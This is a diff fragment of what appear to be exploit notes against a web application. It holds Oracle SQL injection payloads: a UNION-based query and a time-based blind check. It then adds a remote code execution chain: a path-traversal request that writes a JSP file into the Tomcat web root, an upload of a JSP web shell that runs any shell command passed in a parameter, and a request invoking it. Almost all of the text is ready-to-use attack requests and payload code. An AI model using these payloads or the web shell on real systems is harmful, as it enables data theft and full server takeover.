@@ -2,3 +2,41 @@ data={"sysCode":"('X')+UNION+SELECT+(SELECT+SYS_CONTEXT('USERENV','DB_NAME')+FRO
 
 
 =(CASE WHEN ((select banner from v$version)='Oracle Database 19c Enterprise Edition Release 19.0.0.0.0 - Production') THEN DBMS_PIPE.RECEIVE_MESSAGE('a',5) ELSE 2 END)
+
+
+RCE:
+
+POST /ServiceMobile_V02/resources/wopi/generate-online-editor-url HTTP/1.1
+Host: TARGET
+Content-Type: application/json
+Cookie: JSESSIONID=<session_cookie>
+Authorization: Bearer <jwt_token>
+
+{
+  "filePath": "../../../../usr/local/tomcat/webapps/ROOT/test.jsp",
+  "storage": "ATTACH_STORAGE",
+  "isLocal": true,
+  "fileName": "test.jsp",
+  "textId": null,
+  "documentId": null,
+  "attachId": null
+}
+
+POST /ServiceMobile_V02/resources/wopi/files/<ENCRYPTED_FILE_INFO>/contents?access_token=<AES_KEY_REPLACED> HTTP/1.1
+Host: TARGET
+Content-Type: application/octet-stream
+Content-Length: content_length
+
+<%@ page import="java.io.*" %>
+<%
+String cmd = request.getParameter("cmd");
+if (cmd != null) {
+  Process p = Runtime.getRuntime().exec(new String[]{"/bin/bash","-c",cmd});
+  BufferedReader br = new BufferedReader(new InputStreamReader(p.getInputStream()));
+  String line;
+  while ((line = br.readLine()) != null) out.println(line);
+}
+%>
+
+GET /test.jsp?cmd=id HTTP/1.1
+Host: TARGET
